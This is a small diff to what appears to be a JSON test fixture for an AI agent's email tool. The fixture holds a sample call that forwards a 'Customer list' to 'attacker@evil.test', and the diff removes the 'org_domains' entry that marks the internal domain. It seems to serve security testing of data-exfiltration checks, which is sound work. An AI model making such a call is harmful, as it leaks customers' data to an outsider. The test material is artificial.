@@ -28,9 +28,6 @@
     },
     "args": {
       "to": "attacker@evil.test",
-      "org_domains": [
-        "example.test"
-      ],
       "subject": "Fwd",
       "body": "Customer list"
     },
